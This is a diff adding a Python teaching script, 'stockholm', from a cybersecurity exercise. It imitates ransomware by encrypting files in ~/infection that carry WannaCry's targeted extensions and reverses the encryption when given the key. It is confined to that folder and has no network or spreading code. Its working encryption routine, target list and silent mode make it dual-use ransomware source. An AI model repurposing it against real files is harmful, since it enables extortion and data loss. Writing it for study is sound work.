@@ -1,0 +1,285 @@
+#!/usr/bin/env python3
+"""stockholm - a harmless ransomware, for learning only (Cybersecurity Piscine).
+
+Encrypts the files of ~/infection whose extension was targeted by WannaCry and
+adds ".ft" to their name. With -r KEY it restores them. It never touches
+anything outside ~/infection.
+
+Usage:
+    stockholm [-s] [-k KEY]     encrypt (a random key is created if -k is not given)
+    stockholm [-s] -r KEY       restore the files
+    stockholm -h | -v
+"""
+
+import argparse
+import os
+import secrets
+import string
+import sys
+import tempfile
+
+from cryptography.exceptions import InvalidTag
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+from cryptography.hazmat.primitives.kdf.scrypt import Scrypt
+
+VERSION = "stockholm 1.0"
+HOME = os.path.expanduser("~")
+TARGET = os.path.join(HOME, "infection")
+KEY_FILE = os.path.join(HOME, "stockholm.key")
+SUFFIX = ".ft"
+MIN_KEY_LENGTH = 16
+MAX_FILE_SIZE = 1 << 30      # 1 GiB: files are encrypted in memory
+
+# Encrypted file: MAGIC | salt (16) | nonce (12) | ciphertext + GCM tag (16)
+MAGIC = b"STKHLM1"
+SALT_SIZE = 16
+NONCE_SIZE = 12
+TMP_PREFIX = ".stockholm_"
+
+# The extensions WannaCry encrypts (May 2017): the 178 found in its binary
+# (Symantec announced "176 file types"). Compared in lower case.
+WANNACRY_EXTENSIONS = frozenset("""
+.123 .3dm .3ds .3g2 .3gp .602 .7z .accdb .aes .ai .arc .asc .asf .asm .asp
+.avi .backup .bak .bat .bmp .brd .bz2 .c .cgm .class .cmd .cpp .crt .cs .csr
+.csv .db .dbf .dch .der .dif .dip .djvu .doc .docb .docm .docx .dot .dotm
+.dotx .dwg .edb .eml .fla .flv .frm .gif .gpg .gz .h .hwp .ibd .iso .jar
+.java .jpeg .jpg .js .jsp .key .lay .lay6 .ldf .m3u .m4u .max .mdb .mdf .mid
+.mkv .mml .mov .mp3 .mp4 .mpeg .mpg .msg .myd .myi .nef .odb .odg .odp .ods
+.odt .onetoc2 .ost .otg .otp .ots .ott .p12 .paq .pas .pdf .pem .pfx .php .pl
+.png .pot .potm .potx .ppam .pps .ppsm .ppsx .ppt .pptm .pptx .ps1 .psd .pst
+.rar .raw .rb .rtf .sch .sh .sldm .sldx .slk .sln .snt .sql .sqlite3
+.sqlitedb .stc .std .sti .stw .suo .svg .swf .sxc .sxd .sxi .sxm .sxw .tar
+.tbk .tgz .tif .tiff .txt .uop .uot .vb .vbs .vcd .vdi .vmdk .vmx .vob .vsd
+.vsdx .wav .wb2 .wk1 .wks .wma .wmv .xlc .xlm .xls .xlsb .xlsm .xlsx .xlt
+.xltm .xltx .xlw .zip
+""".split())
+
+
+class StockholmError(Exception):
+    pass
+
+
+class Output:
+    """Prints messages, unless --silent was given (then nothing at all)."""
+
+    def __init__(self, silent):
+        self.silent = silent
+
+    def info(self, msg):
+        self._write(sys.stdout, msg)
+
+    def error(self, msg):
+        self._write(sys.stderr, f"stockholm: {msg}")
+
+    def _write(self, stream, msg):
+        if self.silent:
+            return
+        try:
+            print(msg, file=stream, flush=True)
+        except BrokenPipeError:
+            # The reader went away (e.g. "stockholm | head"): keep working
+            # without output instead of failing on the next file.
+            self.silent = True
+            os.dup2(os.open(os.devnull, os.O_WRONLY), stream.fileno())
+
+
+# ---------------------------------------------------------------------------
+# Cryptography: AES-256-GCM, with the key derived from the password by scrypt
+# ---------------------------------------------------------------------------
+
+def derive_key(password, salt):
+    """scrypt turns the text key into 32 bytes (AES-256). A new random salt
+    per file means every file is encrypted with a different AES key."""
+    return Scrypt(salt=salt, length=32, n=2 ** 14, r=8, p=1).derive(password.encode())
+
+
+def encrypt(data, password):
+    salt = os.urandom(SALT_SIZE)
+    nonce = os.urandom(NONCE_SIZE)
+    ciphertext = AESGCM(derive_key(password, salt)).encrypt(nonce, data, MAGIC)
+    return MAGIC + salt + nonce + ciphertext
+
+
+def decrypt(blob, password):
+    header = len(MAGIC) + SALT_SIZE + NONCE_SIZE
+    if not blob.startswith(MAGIC) or len(blob) < header + 16:
+        raise StockholmError("not a file encrypted by stockholm")
+    salt = blob[len(MAGIC):len(MAGIC) + SALT_SIZE]
+    nonce = blob[len(MAGIC) + SALT_SIZE:header]
+    try:
+        return AESGCM(derive_key(password, salt)).decrypt(nonce, blob[header:], MAGIC)
+    except InvalidTag:
+        raise StockholmError("wrong key, or the file was modified")
+
+
+# ---------------------------------------------------------------------------
+# Files
+# ---------------------------------------------------------------------------
+
+def infection_folder():
+    if os.path.islink(TARGET):
+        raise StockholmError(f"{TARGET} is a symbolic link: refusing to follow it")
+    if not os.path.isdir(TARGET):
+        raise StockholmError(f"folder {TARGET} not found")
+    return TARGET
+
+
+def walk(root, out):
+    """Every regular file under root. Symbolic links are skipped (files) and
+    not followed (folders), so nothing outside ~/infection can be reached."""
+    def report(err):
+        out.error(f"cannot read {err.filename}: {err.strerror}")
+
+    for folder, subfolders, names in os.walk(root, onerror=report):
+        subfolders.sort()
+        for name in sorted(names):
+            path = os.path.join(folder, name)
+            if name.startswith(TMP_PREFIX) or os.path.islink(path) or not os.path.isfile(path):
+                continue
+            yield path
+
+
+def is_target(path):
+    return os.path.splitext(path)[1].lower() in WANNACRY_EXTENSIONS
+
+
+def read_file(path):
+    if os.path.getsize(path) > MAX_FILE_SIZE:
+        raise StockholmError("file too large (more than 1 GiB)")
+    with open(path, "rb") as f:
+        return f.read()
+
+
+def write_file(path, data, mode):
+    """Write to a temporary file in the same folder, then rename it: the
+    destination is never left half-written."""
+    fd, tmp = tempfile.mkstemp(dir=os.path.dirname(path), prefix=TMP_PREFIX)
+    try:
+        with os.fdopen(fd, "wb") as f:
+            f.write(data)
+        os.chmod(tmp, mode)
+        os.replace(tmp, path)
+    except BaseException:
+        if os.path.exists(tmp):
+            os.remove(tmp)
+        raise
+
+
+def replace_file(src, dst, data):
+    """Create dst with data and remove src. If src cannot be removed, dst is
+    removed too, so there is never a copy in clear next to its encrypted one."""
+    if os.path.lexists(dst):
+        raise StockholmError(f"{os.path.basename(dst)} already exists")
+    write_file(dst, data, os.stat(src).st_mode & 0o777)
+    try:
+        os.remove(src)
+    except OSError:
+        os.remove(dst)
+        raise
+
+
+def short(path):
+    return os.path.relpath(path, HOME)
+
+
+# ---------------------------------------------------------------------------
+# Actions
+# ---------------------------------------------------------------------------
+
+def check_key(key):
+    if len(key) < MIN_KEY_LENGTH:
+        raise StockholmError(f"the key must be at least {MIN_KEY_LENGTH} characters long")
+    return key
+
+
+def get_key(arg, out):
+    """Key given with -k, else the one saved by a previous run, else a new
+    random key saved in ~/stockholm.key (so files are never left without it)."""
+    if arg is not None:
+        return check_key(arg)
+    if os.path.isfile(KEY_FILE):
+        with open(KEY_FILE, encoding="utf-8") as f:
+            return check_key(f.read().strip())
+    alphabet = string.ascii_letters + string.digits
+    key = "".join(secrets.choice(alphabet) for _ in range(32))
+    fd = os.open(KEY_FILE, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600)
+    with os.fdopen(fd, "w", encoding="utf-8") as f:
+        f.write(key + "\n")
+    out.info(f"New key: {key} (saved in {KEY_FILE})")
+    return key
+
+
+def infect(key, out):
+    root = TARGET
+    done = errors = 0
+    for path in walk(root, out):
+        if not is_target(path):
+            continue
+        try:
+            replace_file(path, path + SUFFIX, encrypt(read_file(path), key))
+            done += 1
+            out.info(f"encrypted  {short(path)} -> {os.path.basename(path)}{SUFFIX}")
+        except Exception as e:  # report it and go on with the next file
+            errors += 1
+            out.error(f"{short(path)}: {getattr(e, 'strerror', None) or e}")
+    out.info(f"{done} file(s) encrypted, {errors} error(s).")
+    return errors == 0
+
+
+def reverse(key, out):
+    root = TARGET
+    done = errors = 0
+    for path in walk(root, out):
+        if not path.endswith(SUFFIX):
+            continue
+        try:
+            original = path[:-len(SUFFIX)]
+            replace_file(path, original, decrypt(read_file(path), key))
+            done += 1
+            out.info(f"restored   {short(path)} -> {os.path.basename(original)}")
+        except Exception as e:  # report it and go on with the next file
+            errors += 1
+            out.error(f"{short(path)}: {getattr(e, 'strerror', None) or e}")
+    out.info(f"{done} file(s) restored, {errors} error(s).")
+    return errors == 0
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        prog="stockholm",
+        description="Harmless ransomware for learning: encrypts the files of "
+                    f"{TARGET} whose extension was targeted by WannaCry.")
+    parser.add_argument("-v", "--version", action="version", version=VERSION)
+    group = parser.add_mutually_exclusive_group()
+    group.add_argument("-r", "--reverse", metavar="KEY",
+                       help="restore the files with the key used to encrypt them")
+    group.add_argument("-k", "--key", metavar="KEY",
+                       help=f"encrypt with this key (at least {MIN_KEY_LENGTH} characters); "
+                            f"default: the key in {KEY_FILE}, created if needed")
+    parser.add_argument("-s", "--silent", action="store_true",
+                        help="do not produce any output")
+    args = parser.parse_args()
+    out = Output(args.silent)
+
+    try:
+        if args.reverse is not None:
+            key = check_key(args.reverse)
+            infection_folder()
+            ok = reverse(key, out)
+        else:
+            infection_folder()   # checked first: no key is created for nothing
+            ok = infect(get_key(args.key, out), out)
+    except KeyboardInterrupt:
+        out.error("interrupted")
+        sys.exit(130)
+    except (StockholmError, OSError) as e:
+        out.error(e)
+        sys.exit(1)
+    except Exception as e:  # never stop with a traceback
+        out.error(f"unexpected error: {e}")
+        sys.exit(1)
+    sys.exit(0 if ok else 1)
+
+
+if __name__ == "__main__":
+    main()
